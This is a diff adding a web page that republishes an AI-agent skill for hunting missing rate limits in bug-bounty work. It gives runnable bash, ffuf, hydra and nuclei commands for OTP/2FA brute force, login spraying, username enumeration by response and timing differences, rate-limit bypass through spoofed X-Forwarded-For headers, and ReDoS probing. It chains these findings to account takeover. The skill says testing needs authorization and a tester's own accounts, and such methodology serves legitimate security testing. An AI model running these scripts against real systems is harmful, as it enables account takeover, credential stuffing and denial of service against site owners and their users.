@@ -1,0 +1,213 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Missing/Weak Rate Limiting — login brute force, OTP/2FA brute force (10^6 keyspace), password-reset-token brute, credential stuffing, username/email enumeration via error-string / status-code / timing differences, w">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-BRUTE-FORCE — Rate Limiting / Brute Force / Enumeration · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-BRUTE-FORCE — Rate Limiting / Brute Force / Enumeration</h1>
+<p class="lede">Hunt Missing/Weak Rate Limiting — login brute force, OTP/2FA brute force (10^6 keyspace), password-reset-token brute, credential stuffing, username/email enumeration via error-string / status-code / timing differences, w</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-brute-force-52e7968ecf/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-brute-force-52e7968ecf-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-brute-force/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-brute-force/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><blockquote><p>Grounding note: this skill is built from published technique classes, not from a curated set of named HackerOne reports. <code>report_count</code> is intentionally <code>0</code> — do not cite an exact payout or report ID you cannot verify. Where a public case is well-documented (e.g. Laxman Muthiyah&#x27;s Instagram password-reset OTP race/rotation research, 2019–2021), it is named below as a <em>technique reference</em>, not a payout claim.</p></blockquote><h4>When to Use</h4><ul><li>A login, OTP/2FA, reset-token, or enumeration endpoint is reachable and rate limiting is unknown or weak.</li><li>You need to distinguish lockout, soft throttle, CAPTCHA injection, and silent shadow-throttling before claiming a missing rate limit.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>hydra</code>, <code>nuclei</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+SESSION_COOKIE=&quot;session=...&quot;   # cookie from your approved test session
+
+# Seed: position 500 in the brute set is the REAL OTP for your own test account.
+# If the loop reaches 500 and the correct code no longer authenticates,
+# the endpoint is silently throttling/dropping — NOT unprotected.
+KNOWN_GOOD=&quot;123456&quot;   # the actual current OTP for YOUR test account
+for n in $(seq 0 600); do
+  CODE=$([ &quot;$n&quot; = &quot;500&quot; ] &amp;&amp; echo &quot;$KNOWN_GOOD&quot; || printf &quot;%06d&quot; &quot;$n&quot;)
+  CODE_RESP=$(curl --max-time 30 --connect-timeout 10 -s -o /tmp/bf_body -w &quot;%{http_code} %{time_total}&quot; \
+    -X POST &quot;https://$TARGET/api/verify-otp&quot; \
+    -H &quot;Content-Type: application/json&quot; -H &quot;Cookie: $SESSION_COOKIE&quot; \
+    -d &quot;{\&quot;otp\&quot;:\&quot;$CODE\&quot;}&quot;)
+  echo &quot;$n $CODE $CODE_RESP $(wc -c &lt;/tmp/bf_body)&quot;
+done
+# Three columns to watch: status, time_total, body size.
+# Rising time_total or a body-size change with status unchanged = shadow throttle.</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>OTP brute force (6-digit = 1,000,000 combinations) with no effective rate limit = Critical ATO bypass.</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>OTP / 2FA brute → MFA bypass → ATO</strong> — no effective rate limit on <code>/verify-otp</code>, full 000000–999999 keyspace reachable</li><li><strong>Password-reset token brute</strong> — short/predictable/non-expiring tokens + no rate limit → ATO (the Instagram 2019 case combined a 6-digit reset code, no rate limit per request-source, and IP rotation to make 10^6 tractable)</li><li><strong>Username/email enumeration → targeted credential stuffing</strong> — valid/invalid distinguishable by response string, status code, or timing, then sprayed with breach corpora</li><li><strong>Coupon / gift-card / referral code brute</strong> — no rate limit on code validation → financial impact</li><li><strong>ReDoS</strong> — attacker-controlled input hits a catastrophic-backtracking regex → CPU exhaustion → DoS</li></ul><hr><h4>CRITICAL: Four rate-limit states — do not collapse them</h4><p>A <code>200</code>/<code>401</code> with no <code>429</code> does <strong>not</strong> mean &quot;no rate limiting&quot;. A rate-limiting skill that only checks for <code>429</code>/lockout produces false negatives. Classify the defense BEFORE concluding, by sending a burst of ~50 requests and watching the <em>full</em> response (status, body, headers, latency, and downstream success):</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">State</th><th scope="col" style="text-align:left">Signal</th><th scope="col" style="text-align:left">Brute still feasible?</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Hard account lockout</strong></td><td style="text-align:left">account disabled after N fails; later <em>correct</em> creds also fail</td><td style="text-align:left">No (but lockout itself can be a DoS finding)</td></tr><tr><td style="text-align:left"><strong>Soft IP throttle</strong></td><td style="text-align:left"><code>429</code> / increasing latency keyed on source IP only</td><td style="text-align:left">Yes — bypass via header/IP rotation (Phase 4)</td></tr><tr><td style="text-align:left"><strong>CAPTCHA injection</strong></td><td style="text-align:left"><code>200</code> but body switches to a CAPTCHA challenge after N</td><td style="text-align:left">Maybe — check if the verify endpoint enforces it server-side or if the API path skips it</td></tr><tr><td style="text-align:left"><strong>Silent shadow-throttle</strong></td><td style="text-align:left"><code>200</code>/<code>401</code> returned for every request, but submissions are <em>dropped</em> — the genuinely-correct OTP/password stops being accepted, or responses become canned</td><td style="text-align:left"><strong>This is the trap.</strong> A naive loop sees &quot;all 200, no 429&quot; and reports &quot;no rate limit&quot; — false.</td></tr></tbody></table></div><p><strong>Shadow-throttle detector</strong> — inject a known-good value at a known position and confirm it still works under load:</p><pre><code class="language-bash"># Seed: position 500 in the brute set is the REAL OTP for your own test account.
+# If the loop reaches 500 and the correct code no longer authenticates,
+# the endpoint is silently throttling/dropping — NOT unprotected.
+KNOWN_GOOD=&quot;123456&quot;   # the actual current OTP for YOUR test account
+for n in $(seq 0 600); do
+  CODE=$([ &quot;$n&quot; = &quot;500&quot; ] &amp;&amp; echo &quot;$KNOWN_GOOD&quot; || printf &quot;%06d&quot; &quot;$n&quot;)
+  CODE_RESP=$(curl --max-time 30 --connect-timeout 10 -s -o /tmp/bf_body -w &quot;%{http_code} %{time_total}&quot; \
+    -X POST &quot;https://$TARGET/api/verify-otp&quot; \
+    -H &quot;Content-Type: application/json&quot; -H &quot;Cookie: $SESSION_COOKIE&quot; \
+    -d &quot;{\&quot;otp\&quot;:\&quot;$CODE\&quot;}&quot;)
+  echo &quot;$n $CODE $CODE_RESP $(wc -c &lt;/tmp/bf_body)&quot;
+done
+# Three columns to watch: status, time_total, body size.
+# Rising time_total or a body-size change with status unchanged = shadow throttle.</code></pre><hr><h4>Step-by-Step Hunting Methodology</h4><h5>Phase 1 — Login Rate Limit Test (classify, don&#x27;t just count 429s)</h5><pre><code class="language-bash"># Send a burst and log status + latency + body length for EACH attempt.
+for i in $(seq 1 50); do
+  read CODE TIME &lt; &lt;(curl --max-time 30 --connect-timeout 10 -s -o /tmp/bf_l -w &quot;%{http_code} %{time_total}\n&quot; \
+    -X POST &quot;https://$TARGET/api/login&quot; \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;username\&quot;:\&quot;test@$TARGET\&quot;,\&quot;password\&quot;:\&quot;wrong$i\&quot;}&quot;)
+  echo &quot;Attempt $i: status=$CODE time=${TIME}s len=$(wc -c &lt;/tmp/bf_l)&quot;
+  sleep 0.1
+done
+# Then CLASSIFY against the 4-state table above. Watch for:
+#   - status flips to 429 / 403  → soft throttle or lockout
+#   - body grows / CAPTCHA token appears → CAPTCHA injection
+#   - latency climbs while status stays 401 → shadow throttle
+#   - genuinely nothing changes across all 50 → candidate &quot;no rate limit&quot; (confirm w/ Phase 2 seed)</code></pre><h5>Phase 2 — OTP / 2FA Brute Force</h5><pre><code class="language-bash"># PRE-REQUISITE: a valid session that is pending OTP verification (your own test account).
+SESSION_COOKIE=&quot;pre-auth-session-after-first-factor&quot;
+
+# ---- 2a. PoC probe: send 101 codes (seq 0..100 is INCLUSIVE = 101 values) ----
+# This ONLY proves the endpoint accepts repeated attempts without 429/lockout.
+# It does NOT prove the full 10^6 keyspace is brute-forcible — see 2b.
+for CODE in $(seq -f &quot;%06g&quot; 0 100); do
+  RESP=$(curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/verify-otp&quot; \
+    -H &quot;Content-Type: application/json&quot; -H &quot;Cookie: $SESSION_COOKIE&quot; \
+    -d &quot;{\&quot;otp\&quot;:\&quot;$CODE\&quot;}&quot; -o /dev/null -w &quot;%{http_code}&quot;)
+  echo &quot;$CODE: $RESP&quot;
+  [ &quot;$RESP&quot; = &quot;429&quot; ] &amp;&amp; { echo &quot;Rate limit at $CODE&quot;; break; }
+done
+# 101 attempts with no 429/lockout → endpoint is a candidate. NOW run the shadow-throttle
+# seed test (above) before claiming &quot;no rate limit&quot;. A clean probe is necessary, not sufficient.
+
+# ---- 2b. Full-keyspace impact proof (only with explicit authorization + your own account) ----
+# Severity rests on 10^6 being REACHABLE, not on 101 codes. Demonstrate tractability:
+#   - keyspace = 10^6 ; observed throughput from 2a (req/s) ; expected hit at ~half keyspace.
+#   - e.g. 50 req/s sustained → ~10^6 / 50 ≈ 5.5 hours worst case, ~2.8h expected. That IS the impact.
+#   - If a code rotates every T seconds, the real bound is (req/s * T) attempts per window.
+#     Brute is only viable if (throughput * code_lifetime) approaches the keyspace, OR if the
+#     code does NOT rotate / reset is unlimited (the Instagram-2019 class).
+# Report the math; do NOT actually exhaust 10^6 against a third party.</code></pre><h5>Phase 3 — Username / Email Enumeration (string AND status AND timing)</h5><pre><code class="language-bash">VALID_USER=&quot;known-user@$TARGET&quot;
+INVALID_USER=&quot;definitely-not-real-xyz123@$TARGET&quot;
+
+# String + status diff
+for U in &quot;$VALID_USER&quot; &quot;$INVALID_USER&quot;; do
+  curl --max-time 30 --connect-timeout 10 -s -o /tmp/bf_e -w &quot;[$U] status=%{http_code} time=%{time_total}s len=%{size_download}\n&quot; \
+    -X POST &quot;https://$TARGET/api/login&quot; -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;email\&quot;:\&quot;$U\&quot;,\&quot;password\&quot;:\&quot;wrongpassword\&quot;}&quot;
+done
+diff &lt;(curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/login&quot; -H &#x27;Content-Type: application/json&#x27; \
+        -d &quot;{\&quot;email\&quot;:\&quot;$VALID_USER\&quot;,\&quot;password\&quot;:\&quot;wrong\&quot;}&quot;) \
+     &lt;(curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/login&quot; -H &#x27;Content-Type: application/json&#x27; \
+        -d &quot;{\&quot;email\&quot;:\&quot;$INVALID_USER\&quot;,\&quot;password\&quot;:\&quot;wrong\&quot;}&quot;)
+# Different message/status/len → enumeration.
+
+# Timing oracle (valid users hash the password, invalid users short-circuit → measurable delta).
+# Sample MANY times and compare medians — a single request is noise, not signal.
+echo &quot;VALID timings:&quot;;   for i in $(seq 1 30); do curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{time_total}\n&quot; \
+  -X POST &quot;https://$TARGET/api/login&quot; -H &#x27;Content-Type: application/json&#x27; \
+  -d &quot;{\&quot;email\&quot;:\&quot;$VALID_USER\&quot;,\&quot;password\&quot;:\&quot;wrong\&quot;}&quot;; done | sort -n | awk &#x27;{a[NR]=$1}END{print a[int(NR/2)]}&#x27;
+echo &quot;INVALID timings:&quot;; for i in $(seq 1 30); do curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{time_total}\n&quot; \
+  -X POST &quot;https://$TARGET/api/login&quot; -H &#x27;Content-Type: application/json&#x27; \
+  -d &quot;{\&quot;email\&quot;:\&quot;$INVALID_USER\&quot;,\&quot;password\&quot;:\&quot;wrong\&quot;}&quot;; done | sort -n | awk &#x27;{a[NR]=$1}END{print a[int(NR/2)]}&#x27;
+# A reproducible median delta (e.g. valid ~180ms vs invalid ~40ms) is a timing-based enum finding.
+
+# Reset + registration enumeration
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/forgot-password&quot; -d &quot;email=$VALID_USER&quot;   | grep -i &quot;sent\|exist\|not found\|registered&quot;
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/forgot-password&quot; -d &quot;email=$INVALID_USER&quot; | grep -i &quot;sent\|exist\|not found\|registered&quot;
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/register&quot;   -d &quot;email=$VALID_USER&quot;    | grep -i &quot;exist\|taken\|already&quot;</code></pre><h5>Phase 4 — IP / Source Rotation Bypass</h5><pre><code class="language-bash"># Per-IP limits are bypassable when the app trusts a client-controlled source header.
+# Rotate the header EVERY request; if the 429 you hit in Phase 1 disappears → broken limit.
+HEADERS=( &quot;X-Forwarded-For&quot; &quot;X-Real-IP&quot; &quot;X-Originating-IP&quot; &quot;X-Client-IP&quot; \
+          &quot;X-Remote-IP&quot; &quot;X-Forwarded&quot; &quot;Forwarded-For&quot; &quot;CF-Connecting-IP&quot; &quot;True-Client-IP&quot; )
+for i in $(seq 1 60); do
+  RAND_IP=&quot;$(shuf -i 1-254 -n1).$(shuf -i 1-254 -n1).$(shuf -i 1-254 -n1).$(shuf -i 1-254 -n1)&quot;
+  ARGS=(); for h in &quot;${HEADERS[@]}&quot;; do ARGS+=(-H &quot;$h: $RAND_IP&quot;); done
+  RESP=$(curl --max-time 30 --connect-timeout 10 -s &quot;${ARGS[@]}&quot; -X POST &quot;https://$TARGET/api/login&quot; \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;email\&quot;:\&quot;test@$TARGET\&quot;,\&quot;password\&quot;:\&quot;wrong$i\&quot;}&quot; -o /dev/null -w &quot;%{http_code}&quot;)
+  echo &quot;Attempt $i (IP $RAND_IP): $RESP&quot;
+done
+# Also try: multiple comma-joined XFF values (&quot;203.0.113.10, 198.51.100.23&quot;), and appending your real IP
+# AFTER a spoofed one — some parsers take first, some last.
+# CONFIRM the bypass: re-run Phase 1 WITHOUT rotation to show the 429 returns. The delta is the proof.</code></pre><h5>Phase 5 — Token Entropy (measure it, don&#x27;t eyeball it)</h5><pre><code class="language-bash"># Collect reset/session/OTP tokens for YOUR OWN test account, then quantify entropy.
+for i in $(seq 1 20); do
+  curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/forgot-password&quot; -d &quot;email=your-test@email.com&quot;
+  # Extract token from the email/link and append to tokens.txt
+  sleep 2
+done
+
+# 1) Shannon entropy / compressibility — low entropy = predictable:
+ent tokens.txt 2&gt;/dev/null || \
+  python3 -c &quot;import sys,math,collections;d=open(&#x27;tokens.txt&#x27;).read();c=collections.Counter(d);n=len(d);\
+print(&#x27;bits/char =&#x27;, -sum(v/n*math.log2(v/n) for v in c.values()))&quot;
+
+# 2) If tokens are hex/base64, decode and look for structure (timestamp, counter, PID):
+while read t; do echo -n &quot;$t -&gt; &quot;; echo -n &quot;$t&quot; | xxd -r -p 2&gt;/dev/null | xxd | head -1; done &lt; tokens.txt
+
+# 3) Sequential / time-correlated test — sort and diff consecutive numeric tokens:
+sort -n tokens.txt | awk &#x27;NR&gt;1{print $1-prev} {prev=$1}&#x27;   # constant/small delta = counter-based
+
+# 4) DEFINITIVE: pipe ~10k tokens through Burp Sequencer (Live capture on the reset
+#    response) — it runs FIPS/NIST randomness tests and reports effective bits of entropy.
+#    &lt; ~64 effective bits on a security token is a finding; the brute-window math follows.</code></pre><h5>Phase 6 — ReDoS Detection</h5><pre><code class="language-bash"># Hit input-validation / search endpoints with catastrophic-backtracking payloads.
+# Classic evil-regex triggers (nested quantifier / overlapping alternation):
+for LEN in 5 10 15 20 25 30; do
+  INPUT=$(python3 -c &quot;print(&#x27;a&#x27;*$LEN + &#x27;!&#x27;)&quot;)              # for (a+)+$  /  (a|a)*$ style regex
+  T=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{time_total}&quot; &quot;https://$TARGET/search?q=$INPUT&quot;)
+  echo &quot;len=$LEN -&gt; ${T}s&quot;
+done
+# Other payload shapes to try by field: email regex → &quot;a@&quot;+&quot;a&quot;*N ; URL regex → &quot;http://&quot;+&quot;a&quot;*N
+# DOUBLING latency per +5 chars (super-linear) = ReDoS. Linear growth = just a slow endpoint, NOT a bug.
+# Confirm with a control: send the same byte-length of a BENIGN string; if it returns fast, the
+# blow-up is regex-driven, not size-driven.</code></pre><hr><h4>Automation</h4><pre><code class="language-bash"># ---- ffuf: OTP brute ----
+# PoC probe (101 codes) — proves acceptance, NOT full keyspace. Note the inclusive seq.
+ffuf -u &quot;https://$TARGET/api/verify-otp&quot; -X POST \
+  -H &quot;Content-Type: application/json&quot; -H &quot;Cookie: session=SESSION&quot; \
+  -d &#x27;{&quot;otp&quot;: &quot;FUZZ&quot;}&#x27; \
+  -w &lt;(seq -f &quot;%06g&quot; 0 100) \
+  -mc all -ac \
+  -rate 50            # cap throughput so YOU can read the rate-limit response, not DoS the target
+
+# FULL keyspace (authorized + your own account only) — generate all 10^6 codes:
+#   seq -f &quot;%06g&quot; 0 999999 &gt; /tmp/otp_full.txt   (then -w /tmp/otp_full.txt)
+# Use -mc all + -ac so ffuf auto-calibrates and you SEE 429/403/CAPTCHA responses instead of
+# filtering them out. -mc 200 alone hides throttling — never brute with -mc 200 only.
+# Add -p 0.1 jitter and watch the Errors/RateLimited counters; stop if the success oracle stops firing.
+
+# ---- hydra: login spray ----
+hydra -l admin@target.com -P ~/wordlists/top-1000.txt &quot;$TARGET&quot; \
+  http-post-form &quot;/api/login:email=^USER^&amp;password=^PASS^:Invalid&quot; -t 4
+
+# ---- nuclei: rate-limit / default-cred templates ----
+nuclei -u &quot;https://$TARGET&quot; -t http/fuzzing/ -t http/default-logins/ -severity medium,high,critical</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">No effective rate limit on OTP (full 10^6 reachable)</td><td style="text-align:left">MFA bypass → ATO</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">Password-reset code brute + IP rotation</td><td style="text-align:left">Reset → ATO (Instagram-2019 class)</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">No rate limit on login + enumeration</td><td style="text-align:left">Credential stuffing with breach corpus</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">IP bypass via X-Forwarded-For et al.</td><td style="text-align:left">Every per-IP limit on the app defeated</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">Predictable / low-entropy reset token</td><td style="text-align:left">Token guess within validity window → ATO</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">ReDoS on a public input field</td><td style="text-align:left">Single-request CPU exhaustion → DoS</td><td style="text-align:left">Medium–High</td></tr><tr><td style="text-align:left">Hard lockout triggerable by attacker</td><td style="text-align:left">Targeted account DoS (lock victim out)</td><td style="text-align:left">Medium</td></tr></tbody></table></div><hr><h4>Validation — false-positive discipline</h4><p>Before writing the report, each must hold:</p><ul><li><strong>OTP/login &quot;no rate limit&quot;</strong>: confirmed against ALL FOUR states — not just absence of <code>429</code>.<br>Shadow-throttle seed test passed (the known-good value still authenticates under burst load).<br>Latency and body-size were monitored, not only status code.</li><li><strong>Full-keyspace claim</strong>: severity is justified by the <em>reachability math</em> (throughput × code-lifetime<br>vs 10^6), not by a 101-code probe. State the numbers in the report.</li><li><strong>Enumeration</strong>: difference is reproducible across ≥20 samples and is a <em>server-state</em> difference<br>(valid vs invalid user), not a server-policy artifact (e.g. a generic &quot;if this email exists we sent…&quot;<br>message is NOT enumeration). For timing, compare medians of many samples, never single requests.</li><li><strong>IP-rotation bypass</strong>: proven by toggling rotation off and showing the <code>429</code> returns. The delta IS<br>the proof; one fast run alone is not.</li><li><strong>Token entropy</strong>: backed by an actual measurement (Burp Sequencer effective-bits, <code>ent</code>, or a<br>demonstrated counter/timestamp structure), not &quot;looks short&quot;.</li><li><strong>ReDoS</strong>: super-linear (doubling) latency growth with a benign-control comparison; linear ≠ ReDoS.</li><li><strong>Scope/impact</strong>: did you reach a real outcome (authenticated session, leaked account list, DoS)?<br>A rate-limit gap with no reachable impact is informational, not Medium.</li></ul><p><strong>Severity:</strong></p><ul><li>Effective brute of OTP/MFA/reset-code → demonstrated ATO path: <strong>Critical</strong></li><li>No login rate limit + working credential-stuffing/IP-bypass: <strong>High</strong></li><li>Predictable security token (measured low entropy): <strong>High</strong></li><li>Username/email enumeration alone: <strong>Low–Medium</strong></li><li>ReDoS with reproducible meaningful server lag: <strong>Medium–High</strong></li><li>Attacker-triggerable hard lockout (account DoS): <strong>Medium</strong></li></ul><h4>Pitfalls</h4><ul><li><strong>Testing without rate-limit awareness</strong> — brute-forcing without <code>-rate</code> and <code>-t</code> flags triggers account lockouts and IP bans. Always test with conservative settings first.</li><li><strong>Single-account testing</strong> — brute-forcing your own test account proves nothing. Need two accounts to demonstrate the attack works against a victim.</li><li><strong>HTTP status code alone as oracle</strong> — 200 vs 403 differential can be misleading. Always diff response bodies; some apps return 200 with different content for valid vs invalid credentials.</li><li><strong>Response timing as sole evidence</strong> — single-sample timing differentials are jitter. Need n&gt;=10 interleaved trials per group with 2-sigma threshold.</li><li><strong>Lockout policy not documented</strong> — if the target has account lockout after N attempts, document it. Brute-force with lockout is high-risk and low-reward.</li><li><strong>Token entropy claims without measurement</strong> — claiming a token is predictable requires actual measurement (Burp Sequencer effective-bits, ent, or demonstrated counter/timestamp structure).</li></ul><hr><h4>Verification</h4><p>Run this self-test to confirm brute-force readiness:</p><ol><li><strong>FFUF rate-limited test</strong> — verify ffuf with rate limiting:<br>PASS: ffuf rate limiting available</li><li><strong>Timing analysis</strong> — verify statistical analysis:<br>FAIL</li><li><strong>Wordlist availability</strong> — confirm password lists:<br>PASS: SecLists present</li></ol><p>All 3 tests verify brute-force probing readiness.</p><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-ato</code></strong> — Brute-force bypass of OTP/MFA is a direct path to Account Takeover. Chain primitive: no rate limit on <code>/verify-otp</code> + 6-digit keyspace (10^6) → attacker enumerates OTP within code lifetime → authenticates as victim → full ATO without password.</li><li><strong><code>hunt-mfa-bypass</code></strong> — Brute-force of the 6-digit OTP is one of 7 MFA bypass patterns (Pattern #4). Chain primitive: OTP validation endpoint accepts repeats without rate limit + code is 6 numeric digits → brute-force 000000–999999 → MFA bypass → ATO.</li><li><strong><code>hunt-auth-bypass</code></strong> — Rate-limit gaps on password-reset or email-verify endpoints create auth bypass chains. Chain primitive: no rate limit on <code>/password-reset</code> token endpoint + short numeric token → brute-force reset token within its validity window → account takeover without user interaction.</li><li><strong><code>hunt-http-smuggling</code></strong> — HTTP/2 Rapid Reset (CVE-2023-44487) is a rate-limit bypass of a different kind — resetting streams before the server counts them. Cross-ref for bypassing request-based rate limits via protocol-level amortization.</li><li><strong><code>hunt-business-logic</code></strong> — Coupon, gift-card, and referral-code brute-forcing are business logic rate-limit gaps. Chain primitive: coupon validation on checkout has no rate limit → attacker enumerates valid coupon codes from a known prefix → unlimited discount on every purchase.</li><li><strong><code>hunt-llm-ai</code></strong> — LLM-based login forms with &quot;forgot password&quot; features may have invisible rate-limit gaps in the backend. Chain primitive: AI chatbot accepts email input for password reset → no rate limit on the backend reset endpoint → token brute → ATO via AI feature.</li><li><strong><code>security-arsenal</code></strong> — Reach for the Rate-Limit Bypass Tables (X-Forwarded-For rotation headers, X-Real-IP, X-Client-IP, CF-Connecting-IP, comma-separated IP chains, null-origin SANDBOXED iframe) and the HTTP/2 multiplex bypass methods.</li><li><strong><code>triage-validation</code></strong> — Apply the 7-Question Gate before reporting. A rate-limit gap is only a finding if you can demonstrate what the brute <em>reaches</em> (authenticated session, OTP validated, password reset, financial discount). A login rate-limit gap without credential stuffing or a valid account list may be informational. Confirm the impact, not just the gap.</li><li><strong><code>password-spray-methodology</code></strong> — Universal password spray pipeline across all protocols + error code differentials</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-brute-force">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-brute-force</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 81e5957e5b4238fa75a36874d41331c0c0348ec36e1fd24e1783305585aa3e38</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
